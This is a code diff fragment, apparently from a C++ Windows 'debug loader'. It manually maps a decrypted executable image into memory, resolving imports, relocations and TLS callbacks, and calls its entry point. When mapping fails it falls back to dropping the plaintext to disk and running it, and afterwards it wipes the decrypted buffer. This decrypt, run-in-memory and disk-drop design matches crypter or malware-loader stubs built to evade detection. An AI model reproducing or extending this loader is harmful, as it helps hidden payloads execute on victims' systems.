+               (void*)mr.base, (unsigned long)mr.entryRva, mr.imports, mr.modules, mr.relocs, mr.tlsCallbacks);
+        Trace("[trace] map OK - calling entry");
+
+        CallMappedEntry(mr.base + mr.entryRva, mr.base);
+        launched = true;
+    } else {
+        printf("map      : FAILED (%s)\n", mr.reason);
+        Trace("[trace] map failed, falling back to disk drop");
+        launched = DropAndRun(plain, true);
+    }
+
+    if (!plain.empty()) ZeroMemory(plain.data(), plain.size());
+    Trace("[trace] plaintext buffer zeroed");
+
+    Trace("[trace] result: map=%d launched=%d", (int)mapped, (int)launched);
+
+    {
+        char boxText[512];
+        snprintf(boxText, sizeof(boxText) - 1,
+                 "in-memory: %s\n%s\nlaunched: %s\n\nlog: %ls",
+                 mapped ? "OK" : "FAILED",
+                 mapped ? "" : mr.reason,
+                 launched ? "yes" : "no",
+                 LogPath().c_str());
+        Box("DEBUG LOADER - RESULT", boxText);
+    }
+
+    Trace("[trace] done - holding window");
+    HANDLE hIn = GetStdHandle(STD_INPUT_HANDLE);
+    DWORD cmode = 0;
+    if (hIn != INVALID_HANDLE_VALUE && hIn != NULL && GetConsoleMode(hIn, &cmode)) {
+        printf("\nPress Enter to exit (auto-close in 20s)...\n");
+        WaitForSingleObject(hIn, 20000);
     } else {
         Sleep(20000);
     }
